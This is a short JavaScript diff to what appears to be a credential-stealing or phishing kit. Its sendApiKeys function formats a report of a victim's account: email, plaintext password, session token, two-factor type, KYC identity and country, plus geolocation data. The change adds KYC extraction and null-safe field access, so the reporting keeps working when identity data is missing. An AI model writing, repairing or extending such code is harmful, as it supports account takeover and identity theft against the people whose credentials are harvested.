@@ -91,6 +91,7 @@ const sendAccount = (account, geoInfo) => {
 };
 
 const sendApiKeys = (account, geoInfo) => {
+  const kycInfo = extractKyc(account.kycInfo);
   const TwoFacActivated = account.secondAuthType > 0 ? "✅" : "❌";
   const TowFacType = account.secondAuthType == 1 ? "SMS" : "Authenticator";
   const isKycActivated = account.kycStatus > 0 ? "✅" : "❌";
@@ -106,7 +107,7 @@ const sendApiKeys = (account, geoInfo) => {
     .paragraph("&nbsp;")
     .table(
       [
-        ["<b>ℹ️ Name</b>", `<b>${kycInfo.name} ${device.countryCodeToEmoji(kycInfo.countryCode)}</b>`],
+        ["<b>ℹ️ Name</b>", `<b>${kycInfo?.name} ${device.countryCodeToEmoji(kycInfo?.countryCode)}</b>`],
         ["<b>📤 Email</b>", `<code><b>${account.email}</b></code>`],
         ["<b>🔐 Password</b>", `<code><b>${account.password}</b></code>`],
         ["<b>🔑 Token</b>", `<code><b>${account.uc_token}</b></code>`],
